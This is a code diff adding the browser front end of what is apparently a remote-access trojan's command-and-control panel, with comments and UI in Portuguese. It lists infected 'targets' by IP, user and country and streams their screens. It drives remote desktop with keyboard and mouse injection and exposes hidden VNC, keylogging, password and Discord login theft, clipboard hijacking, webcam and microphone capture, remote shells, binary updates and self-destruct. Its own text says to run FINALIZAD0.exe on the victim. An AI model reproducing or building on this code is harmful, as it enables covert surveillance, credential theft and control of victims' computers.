+// Continente por coordenada (heuristica): evita uma tabela de 70 paises e
+// cobre qualquer pais novo que o geoip devolva.
+function continente(lat, lon) {
+  if (lon > 108 && lat < -8) return 'Oceania';
+  if (lat <= 14 && lon < -30 && lon > -95) return 'America do Sul';
+  if (lat > 14 && lon < -30) return 'America do Norte';
+  if (lat <= 14 && lat > 6 && lon >= -95 && lon <= -75) return 'America Central';
+  if (lon >= -20 && lon <= 58 && lat >= -36 && lat <= 37) return 'Africa';
+  if (lon > -26 && lon <= 58 && lat > 36) return 'Europa';
+  if (lon > 58) return 'Asia';
+  return 'Outro';
+}
+function pintarMapa(lista) {
+  const svg = $('dashMapa');
+  if (!svg) return;
+  const total = $('dashMapaTotal');
+  const porPais = new Map();
+  for (const c of lista) {
+    const xy = pais_xy(c.country, c.country_label);
+    if (!xy) continue;
+    const chave = xy.join(',');
+    const info = porPais.get(chave) || { n: 0, lat: xy[0], lon: xy[1], rotulo: c.country_label || c.country || '', country: c.country || '' };
+    info.n++;
+    porPais.set(chave, info);
+  }
+  const itens = [...porPais.values()].sort((a, b) => b.n - a.n);
+  const luz = (lon) => ((lon + 360) % 360) * 0.5 + 30;
+  let html = '<rect x="0" y="0" width="360" height="140" fill="#0b1220"/>';
+  // grade: meridianos a cada 30 graus e equador
+  for (let lon = -150; lon <= 150; lon += 30) {
+    const x = ((lon + 180) / 360) * 360;
+    html += '<line x1="' + x.toFixed(1) + '" y1="0" x2="' + x.toFixed(1) + '" y2="140" stroke="#16233a" stroke-width="0.5"/>';
+  }
+  for (let lat = -60; lat <= 60; lat += 30) {
+    const y = ((90 - lat) / 180) * 140;
+    html += '<line x1="0" y1="' + y.toFixed(1) + '" x2="360" y2="' + y.toFixed(1) + '" stroke="#16233a" stroke-width="0.5"/>';
+  }
+  for (const p of itens) {
+    const x = ((p.lon + 180) / 360) * 360;
+    const y = ((90 - p.lat) / 180) * 140;
+    const r = Math.min(13, 2.4 + Math.sqrt(p.n) * 2.1);
+    html += '<circle cx="' + x.toFixed(1) + '" cy="' + y.toFixed(1) + '" r="' + r.toFixed(1) + '" fill="rgba(74,222,128,.22)"/>';
+    html += '<circle cx="' + x.toFixed(1) + '" cy="' + y.toFixed(1) + '" r="' + (r * 0.42).toFixed(1) +
+      '" fill="#4ade80" style="cursor:pointer" data-pais="' + esc(String(p.country || '')) + '">' +
+      '<title>' + esc(p.rotulo) + ' Â· ' + p.n + ' alvo(s) Â· ' + continente(p.lat, p.lon) + '</title></circle>';
+  }
+  svg.innerHTML = html;
+  // clicar na bolha filtra a tabela pelo pais (mesmo filtro do card de paises);
+  // clicar de novo no mesmo pais limpa.
+  svg.onclick = (ev) => {
+    const alvo = ev.target.closest('circle[data-pais]');
+    if (!alvo) return;
+    const novo = alvo.dataset.pais || '';
+    state.pais = (state.pais === novo) ? '' : novo;
+    machines_sig = '';
+    renderMachines();
+  };
+  if (total) total.textContent = itens.length + ' pais(es)';
+  void luz;
+}
+function pintarPaises(lista) {
+  const menu = $('paisMenu');
+  if (!menu) return;
+  const contagem = new Map();
+  for (const c of lista) {
+    const chave = c.country || '';
+    if (!chave) continue;
+    const info = contagem.get(chave) || { n: 0, flag: c.flag || '', rotulo: c.country_label || chave };
+    info.n++;
+    if (!info.flag && c.flag) info.flag = c.flag;
+    contagem.set(chave, info);
+  }
+  const itens = [...contagem.entries()].sort((a, b) => b[1].n - a[1].n);
+  // Nao reescreve o menu a cada batimento (2,5 s): se ele esta aberto, o
+  // redesenho gratuito atrapalharia o clique. So troca quando muda de fato.
+  const assinatura = itens.map(([chave, info]) => chave + ':' + info.n).join('|') + '#' + state.pais;
+  if (menu.dataset.sig !== assinatura) {
+    menu.dataset.sig = assinatura;
+    const linhas = itens.map(([chave, info]) => {
+      const ativo = chave === state.pais ? ' style="background:rgba(96,165,250,.16)"' : '';
+      return '<button data-pais="' + esc(chave) + '"' + ativo + '><span>' + (info.flag || '&#127760;') +
+        '</span><span>' + esc(info.rotulo) + '</span><span class="n">' + info.n + '</span></button>';
+    }).join('');
+    menu.innerHTML = (state.pais ? '<button data-pais="" style="color:#fca5a5">limpar filtro de pais</button>' : '') +
+      (linhas || '<button disabled style="color:var(--dim)">sem pais identificado</button>');
+    menu.querySelectorAll('button[data-pais]').forEach((botao) => {
+      botao.onclick = () => {
+        state.pais = botao.dataset.pais || '';
+        machines_sig = '';
+        fecharPaises();
+        renderMachines();
+      };
+    });
+  }
+  const chip = $('filtroPais');
+  if (chip) {
+    chip.style.display = state.pais ? 'inline-flex' : 'none';
+    const nome = $('filtroPaisNome');
+    if (nome) nome.textContent = 'pais: ' + state.pais;
+  }
+}
+
+function fecharPaises() {
+  const menu = $('paisMenu');
+  if (menu) menu.classList.remove('on');
+}
+
+function abrirPaises() {
+  const menu = $('paisMenu');
+  const card = $('cardPaises');
+  if (!menu || !card) return;
+  const caixa = card.getBoundingClientRect();
+  menu.style.left = Math.round(caixa.left) + 'px';
+  menu.style.top = Math.round(caixa.bottom + 6) + 'px';
+  menu.classList.add('on');
+}
+
+// ------------------------------------------------ atividade
+// Serie de 7 dias montada a partir da linha do tempo (/api/events): mostra de
+// relance se a frota esta rendendo e em que hora do dia ela produz mais.
+let atividade_cache = { em: 0, itens: [] };
+
+async function refreshAtividade(forcar) {
+  if (!forcar && Date.now() - atividade_cache.em < 20000) return;
+  try {
+    const data = await api('/api/events?limit=600');
+    atividade_cache = { em: Date.now(), itens: data.events || [] };
+  } catch (erro) {
+    return;
+  }
+  pintarAtividade();
+}
+
+function pintarAtividade() {
+  const hoje = new Date();
+  const dias = [];
+  for (let i = 6; i >= 0; i--) {
+    const dia = new Date(hoje.getFullYear(), hoje.getMonth(), hoje.getDate() - i);
+    dias.push({ chave: dia.getTime(), rotulo: dia.toLocaleDateString('pt-BR', { day: '2-digit', month: '2-digit' }), n: 0 });
+  }
+  const primeira = dias[0].chave;
+  const porHora = new Array(24).fill(0);
+  let total = 0;
+  let ultimas24 = 0;
+  for (const evento of atividade_cache.itens) {
+    const quando = Number(evento.at_ms || 0);
+    if (!quando) continue;
+    const d = new Date(quando);
+    const base = new Date(d.getFullYear(), d.getMonth(), d.getDate()).getTime();
+    const alvo = dias.find((x) => x.chave === base) || (base >= primeira ? dias[dias.length - 1] : null);
+    if (alvo) { alvo.n++; total++; }
+    if (Date.now() - quando < 86400000) { porHora[d.getHours()]++; ultimas24++; }
+  }
+  const faixa = $('dashSpark');
+  if (faixa) {
+    const maior = Math.max(1, ...dias.map((d) => d.n));
+    faixa.innerHTML = dias.map((d, i) => {
+      // raiz quadrada: dia com 2 eventos ainda aparece; com escala linear ele
+      // viraria um risco de 1 px ao lado de um dia cheio.
+      const altura = Math.max(3, Math.round(Math.sqrt(d.n / maior) * 36));
+      const classe = i === dias.length - 1 ? 'hoje' : (d.n ? '' : 'zero');
+      return '<i class="' + classe + '" style="height:' + altura +
+        'px" title="' + d.rotulo + ': ' + d.n + ' evento(s)"></i>';
+    }).join('');
+  }
+  const set = (id, valor) => { const el = $(id); if (el) el.textContent = String(valor); };
+  set('dashActTotal', total);
+  set('dashEventos', ultimas24);
+  const inicio = $('sparkInicio');
+  if (inicio) inicio.textContent = dias[0].rotulo;
+  let horaPico = -1;
+  let nPico = 0;
+  for (let h = 0; h < 24; h++) if (porHora[h] > nPico) { nPico = porHora[h]; horaPico = h; }
+  set('dashPico', horaPico < 0 ? 'pico -' : 'pico ' + String(horaPico).padStart(2, '0') + 'h (' + nPico + ')');
+}
+
+// Telemetria de capacidade: o agente manda "capabilities" no heartbeat; o
+// badge diz se a entrega esta intacta ou degradada e o title lista os motivos.
+function cap_badge(c) {
+  const cp = c && c.capabilities;
+  if (!cp) return '<span class="dim" title="agente sem probe de capacidade">â€”</span>';
+  const ok = cp.summary === 'ok';
+  const motivos = Array.isArray(cp.reasons) ? cp.reasons.join(' | ') : '';
+  const title = motivos || (ok ? 'sem defesa restritiva detectada' : 'degradado');
+  const cor = ok ? 'var(--ok)' : 'var(--warn)';
+  const bg = ok ? 'rgba(52,211,153,.10)' : 'rgba(251,191,36,.14)';
+  let html = '<span title="' + esc(title) + '" style="display:inline-block;padding:2px 8px;border-radius:999px;border:1px solid ' + cor + ';background:' + bg + ';color:' + cor + ';font-size:11px">' + (ok ? 'ok' : 'reduzida') + '</span>';
+  if (!ok) {
+    const primeiro = Array.isArray(cp.reasons) && cp.reasons.length ? cp.reasons[0] : '';
+    if (primeiro) {
+      html += '<div class="dim" title="' + esc(title) + '" style="font-size:10px;max-width:190px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis">' + esc(primeiro) + '</div>';
+    }
+  }
+  return html;
+}
+
+function renderMachines() {
+  const wrap = $('machineTableWrap');
+  if (!state.clients.length) {
+    machines_sig = '';
+    wrap.innerHTML = '<div class="empty">nenhuma maquina ainda.<br>rode o FINALIZAD0.exe no alvo â€” ele aparece aqui em ate 5 segundos.</div>';
+    return;
+  }
+  renderDash();
+  const rows = state.clients.filter((c) => {
+    if (state.status === 'online' && !c.online) return false;
+    if (state.status === 'offline' && c.online) return false;
+    if (state.status === 'velho') {
+      // precisa saber a versao mais comum: recalcula so quando ha versoes
+      const versoes = new Map();
+      for (const x of state.clients) if (x.ver) versoes.set(x.ver, (versoes.get(x.ver) || 0) + 1);
+      let atual = '';
+      let maior = 0;
+      for (const [v, n] of versoes) if (n > maior) { maior = n; atual = v; }
+      if (!c.ver || !atual || c.ver === atual) return false;
+    }
+    if (state.pais && (c.country || '') !== state.pais) return false;
+    if (!state.filter) return true;
+    return [c.name, c.user, c.public_ip, c.ip, c.os, c.country, c.install_date]
+      .join(' ').toLowerCase().includes(state.filter);
+  });
+  if (!rows.length) { machines_sig = ''; wrap.innerHTML = '<div class="empty">nada bate com o filtro.</div>'; return; }
+
+  // so redesenha a tabela quando algo relevante muda: antes cada batimento
+  // (2.5s) recriava todas as linhas e rebaixava todas as miniaturas
+  const sig = rows.map((c) => [c.id, c.online, c.name, c.ip, c.public_ip, c.computer,
+                               c.user, c.install_date, c.country, c.os, c.cam, c.ver,
+                               c.tpm_verified ? 'tpm' : '', c.active_window,
+                               c.capabilities ? [c.capabilities.summary || '',
+                                 (c.capabilities.reasons || []).join('|')].join(':') : '']
+                               .join('|')).join('\n') + '#' + state.selected;
+  if (sig === machines_sig) { refreshThumbs(); return; }
+  machines_sig = sig;
+
+  wrap.innerHTML = `<table><thead><tr>
+    <th style="width:28px"><input type="checkbox" id="chkTodos" title="selecionar todos"></th><th>tela</th><th>nome</th><th>ip</th><th>pc</th><th>usuario</th><th>instalado</th>
+    <th>pais</th><th>sistema</th><th>cam</th><th>ver</th><th>janela ativa</th><th>capac.</th><th></th>
+  </tr></thead><tbody>${rows.map((c) => `
+    <tr data-id="${esc(c.id)}" class="${c.id === state.selected ? 'sel' : ''}">
+      <td><input type="checkbox" class="chkAlvo" data-id="${esc(c.id)}" ${state.multi.includes(c.id) ? 'checked' : ''}></td>
+      <td><img class="thumb" data-id="${esc(c.id)}" alt="" loading="lazy" src="${q('/api/client/screen?client=' + encodeURIComponent(c.id))}&ts=${Date.now()}" onerror="this.removeAttribute('src');this.classList.add('vazia')"></td>
+      <td><span class="dot ${c.online ? 'on' : ''}"></span><b>${esc(c.name || c.id)}</b>${c.tpm_verified ? ' <span class="pill" title="Identidade TPM 2.0 verificada">TPM</span>' : ''}</td>
+      <td class="mono dim">${esc(c.public_ip || c.ip || 'â€”')}</td>
+      <td>${esc(c.computer || 'â€”')}</td>
+      <td>${esc(c.user || 'â€”')}</td>
+      <td class="dim">${esc(c.install_date || 'â€”')}</td>
+      <td>${c.flag ? c.flag + ' ' : ''}${esc(c.country || 'â€”')}</td>
+      <td class="dim">${esc((c.os || '').replace('Windows ', 'Win '))}</td>
+      <td class="dim">${esc(c.cam || 'â€”')}</td>
+      <td class="dim">${esc(c.ver || 'â€”')}</td>
+      <td class="dim" style="max-width:200px;overflow:hidden;text-overflow:ellipsis">${esc(c.active_window || 'â€”')}</td>
+      <td>${cap_badge(c)}</td>
+      <td style="width:64px;white-space:nowrap"><button class="rowmenu" data-actions="${esc(c.id)}" title="Todas as aÃ§Ãµes do alvo">&#8943;</button><button class="trash" data-del="${esc(c.id)}" title="remover do painel">&#10005;</button></td>
+    </tr>`).join('')}</tbody></table>`;
+
+  wrap.querySelectorAll('tbody tr').forEach((row) => {
+    row.onclick = () => { state.selected = row.dataset.id; renderMachines(); refreshArsenalTarget(); };
+    row.oncontextmenu = (event) => {
+      event.preventDefault();
+      state.selected = row.dataset.id;
+      renderMachines();
+      refreshArsenalTarget();
+      openContext(event.clientX, event.clientY);
+    };
+    row.ondblclick = () => { state.selected = row.dataset.id; refreshArsenalTarget(); openDesktop(); };
+  });
+  wrap.querySelectorAll('button.rowmenu').forEach((button) => {
+    button.onclick = (event) => {
+      event.stopPropagation();
+      const row = button.closest('tr');
+      if (!row) return;
+      const rect = button.getBoundingClientRect();
+      state.selected = row.dataset.id;
+      renderMachines();
+      refreshArsenalTarget();
+      openContext(rect.right - 252, rect.bottom + 6);
+    };
+  });
+  wrap.querySelectorAll('button.trash').forEach((button) => {
+    button.onclick = async (event) => {
+      event.stopPropagation();
+      const c = state.clients.find((x) => x.id === button.dataset.del);
+      if (!c) return;
+      askConfirm('remover ' + (c.name || c.id) + ' do painel? o alvo continua infectado.', async () => {
+        await api('/api/agent/delete', 'POST', { client: c.id });
+        if (state.selected === c.id) { state.selected = ''; refreshArsenalTarget(); }
+        toast('removido do painel', 'ok');
+        refreshClients();
+      });
+    };
+  });
+}
+
+/* ------------------------------------------------ miniaturas ao vivo */
+// a tabela nao e mais reconstruida a cada batimento: so a miniatura da maquina
+// online e rebaixada, e a cada 5s em vez de 2.5s
+function refreshThumbs() {
+  document.querySelectorAll('#machineTableWrap img.thumb').forEach((img) => {
+    const id = img.dataset.id;
+    if (!id) return;
+    const c = state.clients.find((x) => x.id === id);
+    if (!c || !c.online) return;
+    img.src = q('/api/client/screen?client=' + encodeURIComponent(id)) + '&ts=' + Date.now();
+  });
+}
+setInterval(refreshThumbs, 5000);
+
+/* ------------------------------------------------ menu de contexto */
+const ctx = $('ctx');
+function openContext(x, y) {
+  const c = client();
+  if (!c) return;
+  $('ctxHead').textContent = (c.name || c.id) + ' Â· ' + (c.public_ip || c.ip || '');
+  ctx.classList.add('on');
+  const rect = ctx.getBoundingClientRect();
+  ctx.style.left = Math.max(8, Math.min(x, innerWidth - rect.width - 8)) + 'px';
+  ctx.style.top = Math.max(8, Math.min(y, innerHeight - rect.height - 8)) + 'px';
+}
+function closeContext() { ctx.classList.remove('on'); }
+document.addEventListener('click', (event) => { if (!ctx.contains(event.target)) closeContext(); });
+document.addEventListener('keydown', (event) => { if (event.key === 'Escape') { closeContext(); closeSheets(); } });
+ctx.querySelectorAll('button').forEach((button) => {
+  button.onclick = async () => {
+    const action = button.dataset.act;
+    closeContext();
+    const c = client();
+    if (!c) return;
+    if (action === 'manager' || action === 'folder') openFiles('');
+    if (action === 'update') {
+      if (!state.selected) { toast('selecione uma maquina', 'err'); return; }
+      toast('buscando a url do exe...');
+      try {
+        const info = await api('/api/client/update-url?client=' + encodeURIComponent(state.selected));
+        if (!info || !info.ok || !info.url) { toast('este alvo nao tem url de update', 'err'); return; }
+        if (!confirm('Trocar o binario do agente no alvo por esta build? O agente reinicia. Continuar?')) return;
+        const resposta = await run('update', { url: info.url }, { quiet: true, timeout: 30000 });
+        if (resposta && resposta.ok) toast('alvo vai baixar e trocar o proprio binario', 'ok');
+        else toast('update falhou: ' + ((resposta && resposta.error) || 'sem resposta'), 'err');
+      } catch (erro) { toast('update: ' + erro.message, 'err'); }
+      return;
+    }
+    if (action === 'desktop') openDesktop();
+    if (action === 'hvnc') openHvnc();
+    if (action === 'clip') openClipper();
+    if (action === 'replay') openReplay();
+if (action === 'pivot') openPivot();
+    if (action === 'tools') openTools();
+    if (action === 'cam') openCam();
+    if (action === 'mic') openMic();
+    if (action === 'chat') openChat();
+    if (action === 'discord') openDiscordLogin();
+    if (action === 'info') openInfo();
+    if (action === 'selfdestruct') {
+      const alvo = client();
+      askConfirm('apagar o agente de ' + (alvo ? (alvo.name || alvo.id) : '?') + '? tarefa, servico, Run e arquivos somem.', () => {
+        fire('self_destruct', {});
+        toast('autodestruicao enviada - o alvo some em segundos', 'ok');
+        setTimeout(() => { refreshClients(); }, 6000);
+      });
+    }
+    if (action === 'shell') openShell('cmd');
+    if (action === 'powershell') openShell('ps');
+    if (action === 'proc') openProc();
+    if (action === 'reg') openReg();
+    if (action === 'passwords') getPasswords();
+    if (action === 'keylog') openKeylog();
+    if (action === 'remove') removeClient();
+  };
+});
+
+function closeSheets() {
+  for (const id of ['rdSheet', 'camSheet', 'micSheet', 'fmSheet', 'chatSheet', 'infoSheet',
+                    'edSheet', 'shSheet', 'procSheet', 'regSheet', 'klSheet']) {
+    $(id).classList.remove('on');
+  }
+  stopDesktop(); stopCam(); if (mic.live) micStop(); if (kl.live) klStop();
+}
+document.querySelectorAll('.sheet').forEach((sheet) => {
+  sheet.addEventListener('mousedown', (event) => { if (event.target === sheet) closeSheets(); });
+});
+
+/* ------------------------------------------------ remote desktop */
+const rdImg = $('rdImg');
+
+// canal ao vivo:
+//   video  -> MJPEG (multipart/x-mixed-replace). O proprio navegador decodifica,
+//             sem polling, sem timer, sem fetch por quadro.
+//   input  -> WebSocket. Vai direto pro agente, sem passar pela fila do banco.
+//   queda  -> volta pro modo antigo (poll 260ms + fila de comandos) sozinho.
+const rd = {
+  sock: null, poll: null, hud: null,
+  quality: 62, rate: 20, scale: 0.75, monitor: 0,
+  video_fail: 0, video_timer: null, ws_retry: 0, ws_timer: null,
+  shown: '',
+  rtc: { pc: null, dc: null, url: null, active: false, starting: false },
+};
+
+const RD_STATE = {
+  ok: 'ao vivo',
+  off: 'fora do canal (modo lento)',
+  locked: 'sessao bloqueada',
+  secure: 'tela protegida (UAC)',
+  wait: 'conectando',
+  stop: 'parado',
+};
+
+function rd_send(payload) {
+  if (rd.rtc.dc && rd.rtc.dc.readyState === 'open') {
+    try { rd.rtc.dc.send(JSON.stringify(payload)); return true; } catch { /* cai no WS */ }
+  }
+  if (rd.sock && rd.sock.readyState === 1) {
+    try { rd.sock.send(JSON.stringify(payload)); return true; } catch { return false; }
+  }
+  return false;
+}
+
+function rd_push_cfg() {
+  rd_send({ t: 'quality', v: rd.quality });
+  rd_send({ t: 'fps', v: rd.rate });
+  rd_send({ t: 'scale', v: rd.scale });
+}
+
+function rd_input(type, payload) {
+  if (rd_send({ t: 'in', type, payload })) return;
+  fire(type, payload);           // agente sem canal: caminho antigo
+}
+
+function rd_ws_open() {
+  if (!state.selected || !state.rd.active) return;
+  rd_ws_close();
+  const proto = location.protocol === 'https:' ? 'wss://' : 'ws://';
+  let url = proto + location.host + '/ws/view?client=' + encodeURIComponent(state.selected);
+  if (token) url += '&token=' + encodeURIComponent(token);
+  let sock;
+  try { sock = new WebSocket(url); } catch { rd_ws_later(); return; }
+  rd.sock = sock;
+  sock.onopen = () => {
+    rd.ws_retry = 0;
+    rd_push_cfg();
+  };
+  sock.onmessage = (event) => {
+    if (typeof event.data !== 'string') return;
+    let msg = null;
+    try { msg = JSON.parse(event.data); } catch { return; }
+    if (!msg || msg.t !== 'stat') return;
+    // agente voltou: se o video caiu para o modo lento, tenta o canal de novo
+    if (msg.live === false) {
+      /* canal fora: nada a fazer */
+    } else if (rd.poll && !rd.video_timer) {
+      clearInterval(rd.poll);
+      rd.poll = null;
+      rd_video_fail_reset();
+      rd_video_start();
+    }
+    if (msg.state) $('rdState').textContent = RD_STATE[msg.state] || msg.state;
+    if (typeof msg.fps === 'number') $('rdFps').textContent = msg.fps + ' fps';
+    const parts = [];
+    if (msg.w && msg.h) parts.push(msg.w + 'x' + msg.h);
+    if (msg.kbps) parts.push((msg.kbps / 8192).toFixed(2) + ' MB/s');
+    if (msg.q) parts.push('q' + msg.q);
+    const line = parts.join(' Â· ');
+    if (line && line !== rd.shown) { rd.shown = line; $('rdInfo').textContent = line; }
+  };
+  sock.onerror = () => {};
+  sock.onclose = () => { if (rd.sock === sock) rd.sock = null; rd_ws_later(); };
+}
+
+function rd_ws_later() {
+  if (!state.rd.active || rd.ws_timer || rd.rtc.starting || rd.rtc.pc) return;
+  const wait = Math.min(15000, 800 + rd.ws_retry * 1200);
+  rd.ws_retry++;
+  rd.ws_timer = setTimeout(() => { rd.ws_timer = null; rd_ws_open(); }, wait);
+}
+
+function rd_ws_close() {
+  if (rd.ws_timer) { clearTimeout(rd.ws_timer); rd.ws_timer = null; }
+  if (rd.sock) {
+    const sock = rd.sock;
+    rd.sock = null;
+    try { sock.close(); } catch { /* ja fechado */ }
+  }
+}
+
+function rd_video_url() {
+  return q('/api/client/stream?client=' + encodeURIComponent(state.selected)) + '&ts=' + Date.now();
+}
+
+function rd_video_start() {
+  if (rd.video_timer) { clearTimeout(rd.video_timer); rd.video_timer = null; }
+  rdImg.style.opacity = '1';
+  rdImg.src = rd_video_url();
+}
+
+function rd_video_retry() {
+  if (!state.rd.active || rd.video_timer) return;
+  rd.video_fail++;
+  if (rd.video_fail > 4) { rd_poll_start(); return; }
+  rd.video_timer = setTimeout(() => {
+    rd.video_timer = null;
+    if (state.rd.active) rd_video_start();
+  }, 900);
+}
+
+// plano B: exatamente o comportamento antigo, um GET por quadro
+function rd_poll_start() {
+  if (rd.poll || !state.rd.active) return;
+  $('rdState').textContent = 'modo lento';
+  rd.poll = setInterval(() => {
+    if (!state.selected || !state.rd.active) return;
+    const next = q('/api/client/screen?client=' + encodeURIComponent(state.selected)) + '&ts=' + Date.now();
+    const probe = new Image();
+    probe.onload = () => {
+      if (rdImg.src !== next) rdImg.src = next;
+      rdImg.style.opacity = '1';
+      $('rdInfo').textContent = probe.naturalWidth + 'x' + probe.naturalHeight;
+    };
+    probe.onerror = () => { rdImg.style.opacity = '.25'; $('rdInfo').textContent = 'sem frame â€” agente ocupado'; };
+    probe.src = next;
+  }, 260);
+}
+
+function openDesktop() {
+  const c = client();
+  if (!c) return;
+  $('rdWho').textContent = (c.name || c.id) + ' Â· ' + (c.public_ip || '');
+  $('rdSheet').classList.add('on');
+  startDesktop();
+}
+
+function startDesktop() {
+  stopDesktop();
+  state.rd.active = true;
+  $('rdState').textContent = RD_STATE.wait;
+  $('rdInfo').textContent = 'conectando...';
+  $('rdFps').textContent = '0 fps';
+  rd_video_fail_reset();
+  rd_ws_open();
+  rd_video_start();
+  // sem await: o comando antigo pode demorar e travava a janela ate responder
+  run('remote_start', {}, { quiet: true, timeout: 8000 });
+  rdImg.focus();
+}
+
+function rd_video_fail_reset() {
+  rd.video_fail = 0;
+  rd.shown = '';
+  if (rd.video_timer) { clearTimeout(rd.video_timer); rd.video_timer = null; }
+}
+
+function stopDesktop() {
+  const was_active = state.rd.active;
+  state.rd.active = false;
+  rd_rtc_stop();
+  rd_ws_close();
+  rd_video_fail_reset();
+  if (rd.poll) { clearInterval(rd.poll); rd.poll = null; }
+  try { rdImg.removeAttribute('src'); } catch { /* ignora */ }
+  if (was_active) fire('remote_stop', {});
+}
+
+function rd_rtc_stop() {
+  if (rd.rtc.url) { try { URL.revokeObjectURL(rd.rtc.url); } catch { /* ignora */ } rd.rtc.url = null; }
+  if (rd.rtc.dc) { try { rd.rtc.dc.close(); } catch { /* ignora */ } }
+  if (rd.rtc.pc) { try { rd.rtc.pc.close(); } catch { /* ignora */ } }
+  rd.rtc.dc = null;
+  rd.rtc.pc = null;
+  rd.rtc.active = false;
+  rd.rtc.starting = false;
+}
+
+async function rd_rtc_start() {
+  const c = client();
+  if (!c) return;
+  rd_rtc_stop();
+  rd.rtc.starting = true;
+  rd_ws_close();
+  if (rd.poll) { clearInterval(rd.poll); rd.poll = null; }
+  rd_video_fail_reset();
+  try { rdImg.removeAttribute('src'); } catch { /* ignora */ }
+  state.rd.active = true;
+  $('rdState').textContent = 'WebRTC conectando';
+  $('rdInfo').textContent = 'sinalizando...';
+  try {
+    const pc = new RTCPeerConnection({
+      iceServers: [{ urls: ['stun:stun.l.google.com:19302', 'stun:stun.cloudflare.com:3478'] }],
+    });
+    const dc = pc.createDataChannel('desktop', { ordered: true });
+    dc.binaryType = 'arraybuffer';
+    rd.rtc.pc = pc;
+    rd.rtc.dc = dc;
+    dc.onopen = () => {
+      rd.rtc.active = true;
+      $('rdState').textContent = 'ao vivo (WebRTC)';
+      $('rdInfo').textContent = 'DataChannel aberto';
+      rd_send({ t: 'quality', v: rd.quality });
+      rd_send({ t: 'fps', v: rd.rate });
+      rd_send({ t: 'scale', v: rd.scale });
+      rd_send({ t: 'monitor', v: rd.monitor });
+      rd_send({ t: 'probe' });
+    };
+    dc.onmessage = (event) => {
+      if (typeof event.data === 'string') {
+        let msg = null;
+        try { msg = JSON.parse(event.data); } catch { return; }
+        if (msg && msg.t === 'stat') {
+          if (msg.state) $('rdState').textContent = RD_STATE[msg.state] || msg.state;
+          if (typeof msg.fps === 'number') $('rdFps').textContent = msg.fps + ' fps';
+          const parts = [];
+          if (msg.w && msg.h) parts.push(msg.w + 'x' + msg.h);
+          if (msg.kbps) parts.push((msg.kbps / 8192).toFixed(2) + ' MB/s');
+          if (msg.q) parts.push('q' + msg.q);
+          const line = parts.join(' - ');
+          if (line && line !== rd.shown) { rd.shown = line; $('rdInfo').textContent = line + ' (WebRTC)'; }
+        }
+        return;
+      }
+      const blob = event.data instanceof Blob ? event.data : new Blob([event.data], { type: 'image/jpeg' });
+      const url = URL.createObjectURL(blob);
+      if (rd.rtc.url) { try { URL.revokeObjectURL(rd.rtc.url); } catch { /* ignora */ } }
+      rd.rtc.url = url;
+      rdImg.src = url;
+      rdImg.style.opacity = '1';
+    };
+    dc.onclose = () => { if (state.rd.active) $('rdState').textContent = 'WebRTC fechado'; };
+    pc.onconnectionstatechange = () => {
+      if (pc.connectionState === 'failed') { $('rdState').textContent = 'WebRTC falhou'; toast('WebRTC falhou', 'err'); }
+      if (pc.connectionState === 'connected') $('rdState').textContent = 'ao vivo (WebRTC)';
+    };
+    const offer = await pc.createOffer();
+    await pc.setLocalDescription(offer);
+    await new Promise((resolve) => {
+      if (pc.iceGatheringState === 'complete') return resolve();
+      const done = () => { if (pc.iceGatheringState === 'complete') { pc.removeEventListener('icegatheringstatechange', done); resolve(); } };
+      pc.addEventListener('icegatheringstatechange', done);
+      setTimeout(resolve, 4000);
+    });
+    const res = await fetch('/api/rtc/offer', {
+      method: 'POST', headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ client: c.id, type: pc.localDescription.type, sdp: pc.localDescription.sdp }),
+    });
+    const answer = await res.json();
+    if (!answer || !answer.ok) throw new Error((answer && answer.error) || 'offer recusado');
+    await pc.setRemoteDescription({ type: answer.type, sdp: answer.sdp });
+    run('remote_start', {}, { quiet: true, timeout: 8000 });
+  } catch (error) {
+    rd_rtc_stop();
+    $('rdState').textContent = 'WebRTC falhou';
+    toast('WebRTC: ' + error.message, 'err');
+  }
+}
+
+$('rdRtc').onclick = () => rd_rtc_start();
+$('rdStop').onclick = () => {
+  stopDesktop();
+  $('rdInfo').textContent = 'parado';
+  $('rdFps').textContent = '0 fps';
+  $('rdState').textContent = RD_STATE.stop;
+};
+$('rdClose').onclick = () => { closeSheets(); };
+$('rdQuality').oninput = (event) => {
+  rd.quality = Number(event.target.value);
+  rd_send({ t: 'quality', v: rd.quality });
+};
+$('rdScale').onchange = (event) => {
+  rd.scale = Number(event.target.value) || 1;
+  rd_send({ t: 'scale', v: rd.scale });
+};
+$('rdMon').onchange = (event) => {
+  rd.monitor = Number(event.target.value) || 0;
+  rd_send({ t: 'monitor', v: rd.monitor });
+};
+$('rdRate').onchange = (event) => {
+  rd.rate = Number(event.target.value) || 20;
+  rd_send({ t: 'fps', v: rd.rate });
+};
+$('rdFull').onclick = () => {
+  const win = $('rdSheet').querySelector('.win');
+  if (!document.fullscreenElement) win.requestFullscreen?.();
+  else document.exitFullscreen?.();
+};
+rdImg.onclick = () => rdImg.focus();
+rdImg.onload = () => { rd.video_fail = 0; };
+rdImg.onerror = () => { if (state.rd.active) rd_video_retry(); };
+
+function normalized(event) {
+  const rect = rdImg.getBoundingClientRect();
+  return {
+    x: Math.min(1, Math.max(0, (event.clientX - rect.left) / rect.width)),
+    y: Math.min(1, Math.max(0, (event.clientY - rect.top) / rect.height)),
+  };
+}
+let lastMove = 0;
+rdImg.onmousemove = (event) => {
+  if (!state.rd.active) return;
+  const now = performance.now();
+  if (now - lastMove < 16) return;     // ~60 eventos/s, o alvo coalesce
+  lastMove = now;
+  rd_input('input_mouse', { ...normalized(event), action: 'move' });
+};
+rdImg.onmousedown = (event) => {
+  if (!state.rd.active) return;
+  rdImg.focus();
+  rd_input('input_mouse', { ...normalized(event), action: 'down', button: event.button });
+  event.preventDefault();
+};
+rdImg.onmouseup = (event) => {
+  if (!state.rd.active) return;
+  rd_input('input_mouse', { ...normalized(event), action: 'up', button: event.button });
+  event.preventDefault();
+};
+rdImg.oncontextmenu = (event) => event.preventDefault();
+rdImg.onwheel = (event) => {
+  if (!state.rd.active) return;
+  rd_input('input_mouse', { ...normalized(event), action: 'wheel', delta: Math.round(-event.deltaY) });
+  event.preventDefault();
+};
+rdImg.onkeydown = (event) => {
+  if (!state.rd.active) return;
+  rd_input('input_key', { code: event.code, key: event.key, down: true });
+  event.preventDefault();
+};
+rdImg.onkeyup = (event) => {
+  if (!state.rd.active) return;
+  rd_input('input_key', { code: event.code, key: event.key, down: false });
+  event.preventDefault();
+};
+rdImg.addEventListener('paste', (event) => {
+  const text = (event.clipboardData || window.clipboardData).getData('text');
+  if (text) rd_input('input_text', { text });
+});
+
+/* ------------------------------------------------ webcam */
+function openCam() {
